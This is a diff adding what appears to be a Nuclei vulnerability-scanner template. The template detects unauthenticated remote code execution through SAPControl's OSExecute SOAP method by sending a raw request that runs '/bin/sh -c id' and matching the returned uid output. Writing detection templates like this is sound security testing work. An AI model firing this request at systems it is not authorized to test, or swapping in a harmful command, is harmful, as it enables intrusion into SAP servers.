@@ -1,0 +1,34 @@
+id: sap-osexecute-rce
+info:
+  name: SAPControl OSExecute - Remote Code Execution (RCE)
+  severity: critical
+  tags:
+  - misconfig
+  - sap
+  - sapcontrol
+  - soap
+  - rce
+  - osexecute
+requests:
+- raw:
+  - "POST / HTTP/1.1\nHost: {{Hostname}}\nContent-Type: text/xml; charset=UTF-8\nSOAPAction: '\"\"'\n\n<?xml version=\"1.0\"\
+    \ encoding=\"utf-8\"?>\n<SOAP-ENV:Envelope xmlns:SOAP-ENV=\"http://schemas.xmlsoap.org/soap/envelope/\">\n  <SOAP-ENV:Header>\n\
+    \    <sapsess:Session xmlns:sapsess=\"http://www.sap.com/webas/630/soap/features/session/\">\n      <enableSession>true</enableSession>\n\
+    \    </sapsess:Session>\n  </SOAP-ENV:Header>\n  <SOAP-ENV:Body>\n    <ns1:OSExecute xmlns:ns1=\"urn:SAPControl\">\n \
+    \     <command>/bin/sh -c id</command>\n      <async>0</async>\n    </ns1:OSExecute>\n  </SOAP-ENV:Body>\n</SOAP-ENV:Envelope>\n"
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: and
+    words:
+    - OSExecuteResponse
+    - <output>
+  - type: regex
+    part: body
+    condition: or
+    regex:
+    - uid=[0-9]+\(
+  - type: status
+    status:
+    - 200
